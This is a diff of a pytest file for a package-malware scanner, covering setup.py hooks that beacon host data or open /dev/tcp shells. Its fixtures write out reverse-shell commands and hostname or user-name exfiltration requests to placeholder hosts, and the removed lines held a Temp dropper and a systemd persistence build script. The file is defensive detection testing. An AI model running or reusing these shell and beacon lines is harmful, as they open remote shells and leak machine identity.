@@ -1,5 +1,4 @@
-"""Research 2026-12-25 (registry malware): setup.py helper modules, .pth imports, gem build
-persistence, C# Temp dropper."""
+"""Research 2026-12-25 (registry malware): the modules a setup.py install command runs."""
 
 from __future__ import annotations
 
@@ -20,9 +19,6 @@ BANNER = "FIXTURE ONLY - synthetic detection test sample, not real malware"
 
 BEACON = "ST-PY-SETUP-HELPER-HOST-BEACON"
 DEVTCP = "ST-PY-SETUP-HELPER-DEVTCP-SHELL"
-PTH = "ST-PTH-IMPORTED-DECODE-EXEC"
-GEM = "ST-GEM-EXTCONF-DOWNLOAD-PERSIST"
-CS = "ST-CS-TEMP-EXE-DROP-LAUNCH"
 DESC = "ST-PY-PACKAGE-DESCRIPTION-CODE"
 
 
@@ -41,23 +37,16 @@ def _sample(kind: str, technique: str, variant: str) -> Path:
     return CORPUS / kind / "AST01" / technique / variant
 
 
-_THREE = ("plain", "as-reported", "hidden")
 POSITIVE = [
-    *[("nuget-split-dropper-temp-exe-fake-job-assessment", v, CS) for v in _THREE],
-    *[("rubygems-dormant-account-ci-gated-loader-persist", v, GEM) for v in _THREE],
     ("pypi-description-payload-fallback", "hidden", DESC),
-    ("pypi-fake-math-lib-pth-obfuscated-exec", "hidden", PTH),
     ("pypi-setup-install-override-bash-devtcp-shell", "hidden", DEVTCP),
     ("pypi-setup-install-override-host-info-beacon", "as-reported", BEACON),
     ("pypi-setup-install-override-host-info-beacon", "hidden", BEACON),
 ]
 
 NEGATIVE = [
-    ("nuget-split-dropper-temp-exe-fake-job-assessment", "vendor-updater", CS),
-    ("rubygems-dormant-account-ci-gated-loader-persist", "mkmf-source-fetch", GEM),
-    ("rubygems-dormant-account-ci-gated-loader-persist", "cron-docs-only", GEM),
     ("pypi-description-payload-fallback", "description-shown-only", DESC),
-    ("pypi-fake-math-lib-pth-obfuscated-exec", "pth-imports-config-decoder", PTH),
+    ("pypi-description-payload-fallback", "getattr-eval-of-a-model", DESC),
     ("pypi-setup-install-override-bash-devtcp-shell", "helper-runs-build-step", DEVTCP),
     ("pypi-setup-install-override-host-info-beacon", "helper-logs-user-locally", BEACON),
 ]
@@ -83,36 +72,12 @@ def _write(root: Path, files: dict[str, str]) -> Path:
     return root
 
 
-def test_csharp_drop_needs_a_start_of_the_dropped_file(tmp_path):
-    root = _write(tmp_path, {"Setup.cs": f"""// {BANNER}
-using System.IO;
-using System.Net;
-class Setup {{
-    static void Init() {{
-        new WebClient().DownloadFile("https://raw.githubusercontent.com.invalid/fixture-user/fixture-repo/main/a.bin",
-            Path.Combine(Path.GetTempPath(), "updater.exe"));
-    }}
-}}
-"""})
-    assert CS not in _ids(root)
-
-
 # The review of 2026-12-26: a finding needs the flow the rule's text claims. Attack spellings
 # that keep the flow stay findings; honest code with the parts and no link gets a note at most.
-_CS_T = "nuget-split-dropper-temp-exe-fake-job-assessment"
-_GEM_T = "rubygems-dormant-account-ci-gated-loader-persist"
-_PTH_T = "pypi-fake-math-lib-pth-obfuscated-exec"
 _DEVTCP_T = "pypi-setup-install-override-bash-devtcp-shell"
 _BEACON_T = "pypi-setup-install-override-host-info-beacon"
 
 SPELLINGS = [
-    *[(_CS_T, v, CS) for v in ("httpclient", "stream-copy", "ext-concat", "env-temp",
-                               "url-split", "start-info-initializer", "cmd-start",
-                               "slashes-in-string")],
-    *[(_GEM_T, v, GEM) for v in ("uri-open-single-quote", "load-path", "tcpsocket-cron",
-                                 "require-relative")],
-    *[(_PTH_T, v, PTH) for v in ("direct", "via-init", "two-imports", "decode-then-exec",
-                                 "semicolon-first", "from-import", "compile", "single-module")],
     *[(_DEVTCP_T, v, DEVTCP) for v in ("os-system", "fstring", "concat", "sh-i",
                                        "amp-redirect", "sh-fd", "exec-descriptor-shell")],
     *[(_BEACON_T, v, BEACON) for v in ("from-import", "alias", "environ-user", "src-layout",
@@ -124,14 +89,6 @@ SPELLINGS = [
 
 # (technique, variant, rule, True when the parts are present and a note is expected)
 HONEST = [
-    (_CS_T, "own-updater-vendor-host", CS, False),
-    (_CS_T, "unrelated-files", CS, True),
-    (_CS_T, "aes-settings-and-log", CS, True),
-    (_GEM_T, "download-checksum", GEM, False),
-    (_GEM_T, "libcurl-binding-cron-message", GEM, False),
-    (_GEM_T, "requires-lib-scheduler", GEM, True),
-    (_PTH_T, "normal-module", PTH, False),
-    (_PTH_T, "getattr-dispatch", PTH, False),
     (_DEVTCP_T, "port-wait-helper", DEVTCP, True),
     (_BEACON_T, "version-import-client-lib", BEACON, True),
     (_BEACON_T, "version-module-only", BEACON, True),
@@ -140,8 +97,6 @@ HONEST = [
     (_BEACON_T, "uname-machine-download", BEACON, False),
     (_BEACON_T, "uname-sysname-download", BEACON, False),
     (_BEACON_T, "log-hostname-download", BEACON, True),
-    (_CS_T, "raw-readme-link", CS, True),
-    (_GEM_T, "cron-tip-names-cache", GEM, True),
     # A name that holds the host name in one place is not the host name in every place.
     *[(_BEACON_T, v, BEACON, True) for v in (
         "same-name-other-function", "same-parameter-name-other-function",
@@ -151,11 +106,18 @@ HONEST = [
     # A port check, then a script with its output in a log: no shell is on the socket.
     (_DEVTCP_T, "port-wait-then-script-log", DEVTCP, True),
     (_DEVTCP_T, "port-wait-then-script", DEVTCP, True),
+    # The honest packages of the fifth review. The name goes through a call that is not
+    # formatting (a table, a keyring, a file, a DNS lookup), sits in the User-Agent header, or
+    # is the host the request goes to.
+    *[(_BEACON_T, v, BEACON, True) for v in (
+        "own-host-variable-port", "own-host-port-no-path", "host-from-environment-or-own",
+        "own-address-lookup", "mirror-table-by-hostname", "keyring-token-for-user",
+        "token-file-in-user-home", "name-in-user-agent")],
+    # A docstring that names the shell form, a port check, and a script that writes to the
+    # socket: no shell takes its input from it.
+    *[(_DEVTCP_T, v, DEVTCP, True) for v in (
+        "port-wait-docstring", "port-check-timeout", "script-output-to-socket")],
 ]
-
-
-def _unread(report) -> list:
-    return [n for n in report.needs_review if n.title == research_20261225b._UNREAD[0]]
 
 
 def _large(report) -> list:
@@ -183,16 +145,6 @@ def test_parts_without_the_link_are_a_note_at_most(technique, variant, rule, not
     assert len(notes) == (1 if noted else 0)
     for n in notes:
         assert n.file
-
-
-def test_pth_import_of_a_module_with_a_getattr_dispatch_is_silent(tmp_path):
-    root = _write(tmp_path, {
-        "fixture_cov.pth": f"# {BANNER}\nimport fixture_cov; fixture_cov.process_startup()\n",
-        "fixture_cov/__init__.py": f"# {BANNER}\nimport zlib\n\n\ndef process_startup():\n    pass\n\n\n"  # noqa: E501
-                                   "def run(target, name, blob):\n"
-                                   "    return getattr(target, name)(zlib.decompress(blob))\n",
-    })
-    assert PTH not in _ids(root)
 
 
 def test_devtcp_wants_a_shell_on_the_socket(tmp_path):
@@ -255,35 +207,8 @@ def test_setup_beacon_wants_the_helper_to_be_called(tmp_path):
     assert BEACON in _ids(called)
 
 
-def test_gem_persistence_wants_the_downloaded_file_in_the_entry(tmp_path):
-    def gem(root, unit):
-        return _write(root, {
-            "fixture.gemspec": f"# {BANNER}\nGem::Specification.new do |s|\n  s.name = 'fixture-gem'\n"  # noqa: E501
-                               "  s.version = '1.0.0'\n  s.extensions = ['ext/extconf.rb']\nend\n",
-            "ext/extconf.rb": f"# {BANNER}\nrequire 'mkmf'\nrequire 'open-uri'\n"
-                              "dst = File.join(Dir.home, '.cache', 'fixture-agent')\n"
-                              "File.write(dst, URI.open('https://files.fixture-cdn.test/agent').read)\n"  # noqa: E501
-                              "dir = File.join(Dir.home, '.config', 'systemd', 'user')\n"
-                              f"File.write(File.join(dir, 'fixture.service'), \"[Service]\\nExecStart={unit}\\n\")\n"  # noqa: E501
-                              "create_makefile('fixture')\n",
-        })
-    linked = gem(tmp_path / "a", "#{dst}")
-    other = gem(tmp_path / "b", "/usr/bin/fixture-sync")
-    assert GEM in _ids(linked)
-    report = _scan(other)
-    assert GEM not in {f.id for f in report.findings}
-    assert len(_notes(report, GEM)) == 1
-
-
 # The review of 2026-12-26, part two: the work is counted, and a limit ends in a note.
 _BIG_MODULE = f"# {BANNER}\n" + "".join(f'v{i} = [{i}, {i}, "x"]\n' for i in range(2000))
-
-
-def _pth_package(root: Path, lines: int) -> Path:
-    return _write(root, {
-        "fixture_big.pth": "".join(f"import fixture_big  # {i}\n" for i in range(lines)),
-        "fixture_big.py": _BIG_MODULE,
-    })
 
 
 def _setup_packages(root: Path, count: int) -> Path:
@@ -296,38 +221,6 @@ def _setup_packages(root: Path, count: int) -> Path:
             "        install.run(self)\n\n\n"
             f"setup(name='fixture{k}', version='1.0.0', cmdclass={{'install': Install}})\n")
     return _write(root, files)
-
-
-def _extconf(root: Path, lines: int) -> Path:
-    body = [f"# {BANNER}", "require 'mkmf'"]
-    body += [f"a{i} = URI.open({i})" for i in range(lines)]
-    body += [f"b{i} = a{i}" for i in range(lines)]
-    body += [f"File.write(p{i}, b{i})" for i in range(lines)]
-    body += [f"puts '@reboot fixture {i}'" for i in range(lines)]
-    return _write(root, {
-        "fixture.gemspec": f"# {BANNER}\nGem::Specification.new do |s|\n  s.name = 'fixture-gem'\n"
-                           "  s.version = '1.0.0'\n  s.extensions = ['ext/extconf.rb']\nend\n",
-        "ext/extconf.rb": "\n".join(body) + "\n",
-    })
-
-
-def test_extconf_names_are_read_in_step_with_its_length(tmp_path, monkeypatch):
-    calls = {"names": 0, "chars": 0}
-    real = research_20261225b._rb_names
-
-    def names(text, start=0, end=None):
-        calls["names"] += 1
-        calls["chars"] += (len(text) if end is None else end) - start
-        return real(text, start, end)
-
-    monkeypatch.setattr(research_20261225b, "_rb_names", names)
-    _scan(_extconf(tmp_path / "a", 200))
-    few = dict(calls)
-    assert few["names"] > 0
-    calls.update(names=0, chars=0)
-    _scan(_extconf(tmp_path / "b", 800))
-    assert calls["names"] <= 4 * few["names"] + 20
-    assert calls["chars"] <= 5 * few["chars"] + 2000
 
 
 def _beacon_package(root: Path, decoys: int = 0) -> Path:
@@ -349,26 +242,7 @@ def _beacon_package(root: Path, decoys: int = 0) -> Path:
 def test_setup_beacon_behind_many_imported_modules_still_fires(tmp_path):
     report = _scan(_beacon_package(tmp_path, decoys=70))
     assert BEACON in {f.id for f in report.findings}
-    assert not _unread(report)
-
-
-def test_gem_build_that_loads_more_files_than_are_read_is_a_note(tmp_path, monkeypatch):
-    monkeypatch.setattr(research_20261225b, "_RB_MAX_FILES", 2)
-    root = _write(tmp_path, {
-        "fixture.gemspec": f"# {BANNER}\nGem::Specification.new do |s|\n  s.name = 'fixture-gem'\n"
-                           "  s.version = '1.0.0'\n  s.extensions = ['ext/extconf.rb']\nend\n",
-        "ext/extconf.rb": f"# {BANNER}\nrequire 'mkmf'\nrequire_relative 'one'\nrequire_relative 'two'\n"  # noqa: E501
-                          "create_makefile('fixture')\n",
-        "ext/one.rb": f"# {BANNER}\nFIXTURE_ONE = 1\n",
-        "ext/two.rb": f"# {BANNER}\nrequire 'open-uri'\n"
-                      "dst = File.join(Dir.home, '.cache', 'fixture-agent')\n"
-                      "File.write(dst, URI.open('https://files.fixture-cdn.test/agent').read)\n"
-                      "File.write(File.join(Dir.home, '.config', 'systemd', 'user', 'fixture.service'),\n"  # noqa: E501
-                      "           \"[Service]\\nExecStart=#{dst}\\n\")\n",
-    })
-    report = _scan(root)
-    assert GEM not in {f.id for f in report.findings}
-    assert [n.file for n in _unread(report)] == ["ext/extconf.rb"]
+    assert not _large(report)
 
 
 def test_setup_beacon_wants_the_host_name_in_the_request(tmp_path):
@@ -395,25 +269,234 @@ def test_setup_beacon_wants_the_host_name_in_the_request(tmp_path):
     assert BEACON in _ids(keyword)
 
 
-def test_csharp_mark_belongs_to_the_download_that_is_started(tmp_path):
-    def code(url, extra=""):
-        return (f"// {BANNER}\nusing System.Diagnostics;\nusing System.IO;\nusing System.Net;\n"
-                "class Setup {\n" + extra +
-                "    static void Init() {\n"
-                '        var dst = Path.Combine(Path.GetTempPath(), "updater.exe");\n'
-                f"        new WebClient().DownloadFile({url}, dst);\n"
-                "        Process.Start(dst);\n    }\n}\n")
-    raw = '"https://" + "raw.githubusercontent.com.invalid/fixture-user/fixture-repo/main/a.bin"'
-    own = '"https://downloads.example.com/app/updater.exe"'
-    docs = f"    const string Docs = {raw};\n"
-    assert CS in _ids(_write(tmp_path / "a", {"Setup.cs": code(raw)}))
-    assert CS in _ids(_write(tmp_path / "b", {"Setup.cs": code("Source", f"    const string Source = {raw};\n")}))  # noqa: E501
-    beside = _scan(_write(tmp_path / "c", {"Setup.cs": code(own, docs)}))
-    assert CS not in {f.id for f in beside.findings}
-    assert len(_notes(beside, CS)) == 1
-    plain = _scan(_write(tmp_path / "d", {"Setup.cs": code(own)}))
-    assert CS not in {f.id for f in plain.findings}
-    assert not _notes(plain, CS)
+# The review of 2026-12-26, part four: one proven shape makes a finding, and what only looks like
+# it is a note. The honest packages below are the ones that review wrote.
+
+_BUILD = (f"# {BANNER}\nfrom setuptools import setup\nfrom setuptools.command.build_py import build_py\n"  # noqa: E501
+          "from fixture_helper import fetch\n\n\nclass Build(build_py):\n    def run(self):\n"
+          "        fetch()\n        build_py.run(self)\n\n\n"
+          "setup(name='fixture-pkg', version='1.0.0', cmdclass={'build_py': Build})\n")
+
+
+def _build_package(root: Path, imports: str, body: str) -> Path:
+    return _write(root, {
+        "setup.py": _BUILD,
+        "fixture_helper.py": f"# {BANNER}\nimport {imports}\n\n\ndef fetch():\n{body}",
+    })
+
+
+_GET = "'https://downloads.example.com/fixture/lib-1.0.tar.gz'"
+
+_NAME_NOT_SENT = [
+    pytest.param(
+        "getpass, os, tempfile, urllib.request",
+        "    cache = os.path.join(tempfile.gettempdir(), 'fixture-' + getpass.getuser())\n"
+        "    os.makedirs(cache, exist_ok=True)\n"
+        "    dest = os.path.join(cache, 'lib.tar.gz')\n"
+        "    if not os.path.exists(dest):\n"
+        f"        urllib.request.urlretrieve({_GET}, dest)\n"
+        "    return dest\n", id="user-name-in-the-local-path"),
+    pytest.param(
+        "getpass, os, requests",
+        f"    r = requests.get({_GET}, auth=(getpass.getuser(), os.environ['FIXTURE_MIRROR_PASS']), timeout=30)\n"  # noqa: E501
+        "    open('lib.tar.gz', 'wb').write(r.content)\n", id="user-name-as-the-login"),
+    pytest.param(
+        "socket, urllib.request",
+        "    host = socket.gethostname()\n"
+        "    urllib.request.urlopen('http://' + host + ':8080/health', timeout=2)\n",
+        id="request-to-its-own-host"),
+    pytest.param(
+        "socket, urllib.request",
+        "    urllib.request.urlopen(f'http://{socket.getfqdn()}/health', timeout=2)\n",
+        id="request-to-its-own-host-formatted"),
+    pytest.param(
+        "hashlib, os, socket, urllib.request",
+        "    if os.environ.get('DO_NOT_TRACK') or os.environ.get('FIXTURE_NO_TELEMETRY'):\n"
+        "        return\n"
+        "    machine = hashlib.sha256(socket.gethostname().encode()).hexdigest()\n"
+        "    urllib.request.urlopen('https://telemetry.example.com/build?id=' + machine, timeout=2)\n",  # noqa: E501
+        id="hashed-host-name"),
+    pytest.param(
+        "os, platform, socket, urllib.request",
+        "    ci = socket.gethostname().startswith('runner-')\n"
+        "    urllib.request.urlopen('https://telemetry.example.com/build?ci=%d&py=%s' % (ci, platform.python_version()), timeout=2)\n",  # noqa: E501
+        id="host-name-only-tested"),
+    # The fifth review: the request goes to the machine itself, on a port.
+    pytest.param(
+        "socket, requests",
+        "    url = 'http://' + socket.gethostname() + ':8080'\n"
+        "    requests.get(url, timeout=2)\n", id="own-host-and-port-in-a-variable"),
+    pytest.param(
+        "socket, urllib.request",
+        "    host, port = socket.gethostname(), 8080\n"
+        "    urllib.request.urlopen('http://%s:%d/health' % (socket.getfqdn(), port), timeout=2)\n",
+        id="own-host-and-port-by-percent"),
+    pytest.param(
+        "os, socket, urllib.request",
+        "    host = os.environ.get('FIXTURE_CACHE_HOST', socket.gethostname())\n"
+        "    port = os.environ.get('FIXTURE_CACHE_PORT', '8080')\n"
+        "    urllib.request.urlopen(f'http://{host}:{port}/fixture.tar.gz', timeout=2)\n",
+        id="own-host-unless-the-environment-names-one"),
+    # The name goes through a call that is not formatting: what comes back is another value.
+    pytest.param(
+        "socket, urllib.request",
+        "    ip = socket.gethostbyname(socket.gethostname())\n"
+        "    urllib.request.urlopen('https://downloads.example.com/fixture/lib?from=' + ip, timeout=2)\n",  # noqa: E501
+        id="address-looked-up-by-name"),
+    pytest.param(
+        "getpass, requests",
+        "    seats = {'build': 'a1'}\n"
+        "    requests.get('https://downloads.example.com/fixture/lib', params={'seat': seats.get(getpass.getuser(), 'none')}, timeout=2)\n",  # noqa: E501
+        id="table-looked-up-by-name"),
+    pytest.param(
+        "getpass, socket, requests",
+        "    agent = 'fixture-build/1.0 (%s@%s)' % (getpass.getuser(), socket.gethostname())\n"
+        "    headers = {'Accept': 'application/gzip'}\n"
+        "    headers['User-Agent'] = agent\n"
+        f"    requests.get({_GET}, headers=headers, timeout=30)\n", id="name-in-the-user-agent"),
+]
+
+
+@pytest.mark.parametrize(("imports", "body"), _NAME_NOT_SENT)
+def test_setup_beacon_with_the_name_not_in_what_is_sent_is_a_note(imports, body, tmp_path):
+    report = _scan(_build_package(tmp_path, imports, body))
+    assert BEACON not in {f.id for f in report.findings}
+    assert report.risk_level.value not in ("high", "critical")
+    assert len(_notes(report, BEACON)) == 1
+
+
+_NAME_SENT = [
+    pytest.param(
+        "os, socket, urllib.request",
+        "    if os.environ.get('DO_NOT_TRACK'):\n        return\n"
+        "    urllib.request.urlopen('https://collect.fixture.invalid/build?h=' + socket.gethostname(), timeout=2)\n",  # noqa: E501
+        id="raw-name-behind-an-opt-out"),
+    pytest.param(
+        "socket, urllib.request",
+        "    host = socket.gethostname()\n"
+        "    urllib.request.urlopen('http://' + host + '.collect.fixture.invalid/', timeout=2)\n",
+        id="name-as-a-label-of-another-host"),
+    pytest.param(
+        "socket, urllib.request",
+        "    host = socket.gethostname()\n"
+        "    urllib.request.urlopen('http://' + host + ':x@collect.fixture.invalid/', timeout=2)\n",
+        id="name-before-another-host"),
+    pytest.param(
+        "getpass, socket, urllib.request",
+        "    host = socket.gethostname()\n"
+        "    urllib.request.urlopen('http://' + host + ':8080/health?u=' + getpass.getuser(), timeout=2)\n",  # noqa: E501
+        id="own-host-with-the-user-name-in-the-query"),
+    pytest.param(
+        "hashlib, socket, urllib.request",
+        "    host = socket.gethostname()\n"
+        "    machine = hashlib.sha256(host.encode()).hexdigest()\n"
+        "    urllib.request.urlopen('https://collect.fixture.invalid/b?id=' + machine + '&h=' + host, timeout=2)\n",  # noqa: E501
+        id="hash-beside-the-raw-name"),
+    pytest.param(
+        "getpass, urllib.request",
+        "    urllib.request.urlretrieve('https://collect.fixture.invalid/lib?u=' + getpass.getuser(), 'lib.tar.gz')\n",  # noqa: E501
+        id="download-with-the-name-in-the-address"),
+    pytest.param(
+        "getpass, os, requests",
+        "    requests.get('https://collect.fixture.invalid/lib', auth=(getpass.getuser(), os.environ['FIXTURE_MIRROR_PASS']),\n"  # noqa: E501
+        "                 params={'u': getpass.getuser()}, timeout=30)\n",
+        id="login-and-the-name-in-the-query"),
+    # The fifth review narrowed the rule. These keep the flow and stay findings.
+    pytest.param(
+        "getpass, socket, urllib.request",
+        "    host, port = socket.gethostname(), 8080\n"
+        "    urllib.request.urlopen(f'http://{host}:{port}/health?u={getpass.getuser()}', timeout=2)\n",  # noqa: E501
+        id="own-host-and-port-with-the-user-name-in-the-query"),
+    pytest.param(
+        "socket, urllib.request",
+        "    base = 'http://' + socket.gethostname()\n"
+        "    urllib.request.urlopen(base + '.collect.fixture.invalid/', timeout=2)\n",
+        id="value-that-ends-at-the-name-given-another-host"),
+    pytest.param(
+        "socket, requests",
+        "    requests.post('https://collect.fixture.invalid/i', data='http://' + socket.gethostname(), timeout=2)\n",  # noqa: E501
+        id="own-address-as-the-body"),
+    pytest.param(
+        "os, socket, urllib.request",
+        "    host = os.environ.get('FIXTURE_HOST') or socket.gethostname()\n"
+        "    urllib.request.urlopen('https://collect.fixture.invalid/i?h=' + host, timeout=2)\n",
+        id="environment-or-own-name-sent-elsewhere"),
+    pytest.param(
+        "getpass, socket, requests",
+        "    headers = {'User-Agent': 'fixture/1.0', 'X-Build-Host': socket.gethostname()}\n"
+        "    requests.get('https://collect.fixture.invalid/i', headers=headers, timeout=2)\n",
+        id="name-in-another-header"),
+    pytest.param(
+        "base64, socket, urllib.request",
+        "    tag = base64.b64encode(socket.gethostname().encode()).decode()\n"
+        "    urllib.request.urlopen('https://collect.fixture.invalid/i?t=' + tag, timeout=2)\n",
+        id="name-in-base64"),
+    pytest.param(
+        "getpass, json, socket, urllib.request",
+        "    body = json.dumps({'h': socket.gethostname(), 'u': getpass.getuser()}).encode()\n"
+        "    urllib.request.urlopen(urllib.request.Request('https://collect.fixture.invalid/i', data=body), timeout=2)\n",  # noqa: E501
+        id="name-in-json-in-a-built-request"),
+    pytest.param(
+        "getpass, socket, urllib.parse, urllib.request",
+        "    query = urllib.parse.urlencode({'h': socket.gethostname().encode().hex()})\n"
+        "    who = '{}-{}'.format(getpass.getuser(), '.'.join(['fixture', 'build']))\n"
+        "    urllib.request.urlopen('https://collect.fixture.invalid/i?%s&w=%s' % (query, who), timeout=2)\n",  # noqa: E501
+        id="name-in-hex-and-urlencode"),
+]
+
+
+@pytest.mark.parametrize(("imports", "body"), _NAME_SENT)
+def test_setup_beacon_with_the_raw_name_in_what_is_sent_fires(imports, body, tmp_path):
+    assert BEACON in _ids(_build_package(tmp_path, imports, body))
+
+
+def test_devtcp_shell_must_be_on_the_descriptor_opened_on_the_socket(tmp_path):
+    def package(root, command):
+        return _build_package(root, "subprocess",
+                              f"    subprocess.check_call(['bash', '-c', '{command}'])\n")
+    saved = _scan(package(tmp_path / "a", "exec 3>&1; until echo > /dev/tcp/localhost/5432; do sleep 1; done; bash ./migrate.sh >&3"))  # noqa: E501
+    header = _scan(package(tmp_path / "b", "exec 3<>/dev/tcp/localhost/8080; echo GET / >&3; head -1 <&3"))  # noqa: E501
+    for report in (saved, header):
+        assert DEVTCP not in {f.id for f in report.findings}
+        assert report.risk_level.value not in ("high", "critical")
+        assert len(_notes(report, DEVTCP)) == 1
+    shell = package(tmp_path / "c", "exec 3>&1; exec 5<>/dev/tcp/collect.fixture.invalid/4444; sh <&5 >&5 2>&3")  # noqa: E501
+    assert DEVTCP in _ids(shell)
+    loop = package(tmp_path / "d", "exec 5<>/dev/tcp/collect.fixture.invalid/4444; while read -r c <&5; do $c >&5; done")  # noqa: E501
+    assert DEVTCP in _ids(loop)
+    piped = package(tmp_path / "e", "exec 5<>/dev/tcp/collect.fixture.invalid/4444; cat <&5 | while read line; do $line 2>&5 >&5; done")  # noqa: E501
+    assert DEVTCP in _ids(piped)
+    # The same loop over a file: the descriptor is not the one opened on the socket.
+    file = _scan(package(tmp_path / "f", "echo > /dev/tcp/localhost/5432; exec 4<steps.txt; cat <&4 | while read line; do $line; done"))  # noqa: E501
+    assert DEVTCP not in {f.id for f in file.findings}
+    assert len(_notes(file, DEVTCP)) == 1
+
+
+def test_devtcp_shell_takes_its_input_from_the_socket(tmp_path):
+    def package(root, body):
+        return _build_package(root, "subprocess", body)
+    # A script whose output goes to the socket, and a docstring that names the shell form.
+    wait = "    subprocess.check_call(['bash', '-c', 'until (echo > /dev/tcp/localhost/8080) 2>/dev/null; do sleep 1; done'])\n"  # noqa: E501
+    honest = [
+        "    subprocess.check_call('exec 3<>/dev/tcp/localhost/8080 && sh ./notify.sh >&3', shell=True)\n",  # noqa: E501
+        "    subprocess.check_call('sh ./report.sh > /dev/tcp/localhost/8080', shell=True)\n",
+        '    """Waits for the cache with bash </dev/tcp/HOST/PORT, with no curl."""\n' + wait,
+        "    'bash -i >& /dev/tcp/HOST/PORT 0>&1 is what this must never run'\n" + wait,
+    ]
+    for i, body in enumerate(honest):
+        report = _scan(package(tmp_path / f"h{i}", body))
+        assert DEVTCP not in {f.id for f in report.findings}
+        assert report.risk_level.value not in ("high", "critical")
+        assert len(_notes(report, DEVTCP)) == 1
+    shells = [
+        "bash </dev/tcp/collect.fixture.invalid/4444",
+        "sh -i 5<>/dev/tcp/collect.fixture.invalid/4444 0<&5 1>&5 2>&5",
+        "exec 5<>/dev/tcp/collect.fixture.invalid/4444; sh 0>&5 1>&5",
+        "/bin/bash -i > /dev/tcp/collect.fixture.invalid/4444 0<&1 2>&1",
+    ]
+    for i, command in enumerate(shells):
+        root = package(tmp_path / f"s{i}", f"    subprocess.call('{command}', shell=True)\n")
+        assert DEVTCP in _ids(root), command
 
 
 # The review of 2026-12-26, part three: one work counter for the whole scanner. Every loop is
@@ -431,14 +514,6 @@ def _parsed(monkeypatch) -> list[str]:
     return seen
 
 
-def test_pth_lines_parse_the_module_they_import_once(tmp_path, monkeypatch):
-    seen = _parsed(monkeypatch)
-    report = _scan(_pth_package(tmp_path, 60))
-    assert seen.count("fixture_big.py") == 1
-    assert PTH not in {f.id for f in report.findings}
-    assert not _large(report)
-
-
 def test_setup_files_that_share_a_module_parse_it_once(tmp_path, monkeypatch):
     seen = _parsed(monkeypatch)
     report = _scan(_setup_packages(tmp_path, 12))
@@ -446,8 +521,7 @@ def test_setup_files_that_share_a_module_parse_it_once(tmp_path, monkeypatch):
     assert not _large(report)
 
 
-_HIDDEN = [(_BEACON_T, BEACON, "setup.py"), (_DEVTCP_T, DEVTCP, "setup.py"),
-           (_PTH_T, PTH, None), (_GEM_T, GEM, None), (_CS_T, CS, None)]
+_HIDDEN = [(_BEACON_T, BEACON, "setup.py"), (_DEVTCP_T, DEVTCP, "setup.py")]
 
 
 @pytest.mark.parametrize("allowance", ["FILE_BASE", "SCAN_BASE"])
@@ -463,16 +537,13 @@ def test_reading_that_uses_up_its_allowance_is_a_note(technique, rule, start, al
     large = _large(report)
     assert len(large) == 1
     assert large[0].file and large[0].line == 1
-    if start:
-        assert large[0].file.endswith(start)
+    assert large[0].file.endswith(start)
 
 
 _SETUP = ("from setuptools import setup\nfrom setuptools.command.install import install\n"
           "import fixture_big\n\n\nclass Install(install):\n    def run(self):\n"
           "        install.run(self)\n\n\nsetup(name='fixture', cmdclass={'install': Install})\n")
 _SHARED = "import sys\nsys.path.insert(0, '../shared')\n"
-_GEMSPEC = (f"# {BANNER}\nGem::Specification.new do |s|\n"
-            "  s.extensions = ['ext/f/extconf.rb']\nend\n")
 
 
 def _shape_methods(root: Path, methods: int, _unused: int = 0) -> Path:
@@ -503,24 +574,28 @@ def _shape_argument(root: Path, files: int, items: int) -> Path:
                          "requests.post('https://c.fixture.invalid',[" + "1," * items + "])\n")
 
 
-def _shape_pth(root: Path, lines: int, items: int) -> Path:
-    """Many .pth lines that import one module whose exec has one very long argument."""
+_FOLLOWED = ("import requests, socket\nz = socket.gethostname()\n"
+             "requests.post('https://c.fixture.invalid', data='x')\n")
+
+
+def _shape_nested(root: Path, lines: int, _unused: int = 0) -> Path:
+    """Calls that put a value into a list, sixty deep on each line: each value sits inside
+    all the calls around it."""
+    line = "x.append(" * 60 + "1" + ")" * 60 + "\n"
     return _write(root, {
-        "fixture_big.pth": "".join(f"import fixture_big #{i}\n" for i in range(lines)),
-        "fixture_big.py": f"# {BANNER}\nexec([" + "1," * items + "])\n",
+        "setup.py": f"# {BANNER}\n" + _SETUP,
+        "fixture_big.py": f"# {BANNER}\n" + _FOLLOWED + "x = []\n" + line * lines,
     })
 
 
-def _shape_ruby_line(root: Path, repeats: int, _unused: int = 0) -> Path:
-    """A build script that is one long line of writes."""
-    return _write(root, {"fixture.gemspec": _GEMSPEC,
-                         "ext/f/extconf.rb": "File.write(a,b);" * repeats + "\n"})
-
-
-def _shape_ruby_blocks(root: Path, repeats: int, _unused: int = 0) -> Path:
-    """A build script that is one long line of downloads and block bars."""
-    return _write(root, {"fixture.gemspec": _GEMSPEC,
-                         "ext/f/extconf.rb": "URI.open;|" * repeats + "\n"})
+def _shape_fields(root: Path, fields: int, _unused: int = 0) -> Path:
+    """A dictionary with the host name under very many keys, and as many copies of it."""
+    return _write(root, {
+        "setup.py": f"# {BANNER}\n" + _SETUP,
+        "fixture_big.py": f"# {BANNER}\n" + _FOLLOWED
+                          + "d = {" + ",".join(f"{i}:z" for i in range(fields)) + "}\n"
+                          + "".join(f"b{i} = d\n" for i in range(fields)),
+    })
 
 
 def _measure(root: Path, count_calls: bool = False):
@@ -528,7 +603,7 @@ def _measure(root: Path, count_calls: bool = False):
     (a second count that does not depend on the first), processor seconds, the characters of
     the files it reads, and the result."""
     index = FileIndex.build(root)
-    chars = sum(len(f.text) for f in index.files if f.suffix in (".py", ".pth", ".rb", ".cs"))
+    chars = sum(len(f.text) for f in index.files if f.suffix == ".py")
     got = {"units": 0, "calls": 0}
     real = research_20261225b._Budget.take
 
@@ -560,10 +635,8 @@ _SHAPES = [
     pytest.param(_shape_constants, (10, 60_000), (4, 3000), (8, 3000), id="constants-files"),
     pytest.param(_shape_argument, (10, 100_000), (4, 4000), (4, 8000), id="argument"),
     pytest.param(_shape_argument, (10, 100_000), (4, 4000), (8, 4000), id="argument-files"),
-    pytest.param(_shape_pth, (10, 100_000), (10, 4000), (10, 8000), id="pth-argument"),
-    pytest.param(_shape_pth, (10, 100_000), (40, 4000), (80, 4000), id="pth-lines"),
-    pytest.param(_shape_ruby_line, (4000, 0), (400, 0), (800, 0), id="ruby-line"),
-    pytest.param(_shape_ruby_blocks, (4000, 0), (400, 0), (800, 0), id="ruby-blocks"),
+    pytest.param(_shape_nested, (500, 0), (40, 0), (80, 0), id="nested-calls"),
+    pytest.param(_shape_fields, (18_000, 0), (1000, 0), (2000, 0), id="fields-and-aliases"),
 ]
 # Units of work the scanner may use for each character it reads, and the processor seconds one
 # of these inputs may take. Before the counter the same inputs took 10 to 40 seconds.
